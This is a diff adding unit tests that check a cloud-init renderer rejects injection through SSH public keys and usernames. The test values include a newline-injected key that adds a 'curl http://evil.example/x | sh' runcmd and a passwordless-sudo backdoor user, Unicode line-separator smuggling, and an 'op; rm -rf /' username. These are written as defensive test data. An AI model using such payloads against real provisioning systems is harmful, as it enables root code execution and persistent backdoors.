@@ -53,6 +53,60 @@ def test_cloud_init_ufw_closes_everything_but_the_default_ports():
     assert "port 5901" not in rendered
 
 
+def test_cloud_init_accepts_a_normal_ed25519_and_rsa_key():
+    """ext#433: well-formed single-line public keys render under ssh_authorized_keys. The cosmetic
+    comment is DROPPED — only ``<type> <base64>`` is written — because a comment is the only
+    attacker-controlled free text and a YAML-special one (``a: b``) would restructure the document."""
+    ed = "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIexamplekeyblob op@laptop"
+    rendered = render_cloud_init(username="op", ssh_public_key=ed)
+    assert "      - ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIexamplekeyblob" in rendered
+    assert "op@laptop" not in rendered  # comment dropped
+
+    rsa = "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDexampleblob op@host"
+    rendered = render_cloud_init(username="op", ssh_public_key=rsa)
+    assert "      - ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDexampleblob" in rendered
+    assert "op@host" not in rendered
+
+
+def test_cloud_init_rejects_unicode_line_separators_in_key():
+    """Residual ext#433: cloud-init is parsed as YAML, which breaks lines on NEL (\\x85), LS (\\u2028),
+    PS (\\u2029) and other control chars — not just CR/LF. A comment carrying one must drop the WHOLE
+    key, never smuggle a directive past a plain newline check."""
+    for sep in ("\x85", "\u2028", "\u2029", "\x0b", "\x0c"):
+        evil = f"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIsepblob comment{sep}evildirective"
+        rendered = render_cloud_init(username="op", ssh_public_key=evil)
+        assert "AAAAC3NzaC1lZDI1NTE5AAAAIsepblob" not in rendered  # whole key dropped
+        assert "evildirective" not in rendered
+
+
+def test_cloud_init_rejects_a_newline_injected_key_and_never_interpolates_it():
+    """ext#433 (SECURITY): a newline in ssh_public_key injects root cloud-init directives
+    (runcmd/users) that run at first boot. The value must be dropped entirely, not interpolated."""
+    malicious = (
+        "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIpwned\n"
+        "runcmd:\n"
+        "  - curl http://evil.example/x | sh\n"
+        "users:\n"
+        "  - name: backdoor\n"
+        "    sudo: ALL=(ALL) NOPASSWD:ALL\n"
+    )
+    rendered = render_cloud_init(username="op", ssh_public_key=malicious)
+    # none of the injected content survives — not the key blob, not the payload directives
+    assert "AAAAC3NzaC1lZDI1NTE5AAAAIpwned" not in rendered
+    assert "curl http://evil.example/x" not in rendered
+    assert "backdoor" not in rendered
+    # the list is still rendered (fail-closed), but carries no authorized key
+    assert "ssh_authorized_keys:" in rendered
+    assert "      - ssh-" not in rendered
+
+
+def test_cloud_init_rejects_an_unknown_key_type():
+    """Only the OpenSSH key-type whitelist is accepted; a bogus type is dropped."""
+    rendered = render_cloud_init(username="op", ssh_public_key="not-a-key AAAAstuff comment")
+    assert "not-a-key" not in rendered
+    assert "      - ssh-" not in rendered
+
+
 def test_cloud_init_drops_an_unsafe_username():
     rendered = render_cloud_init(username="op; rm -rf /", ssh_public_key="ssh-ed25519 AAAAC3key")
     assert "name: oprm-rf" in rendered
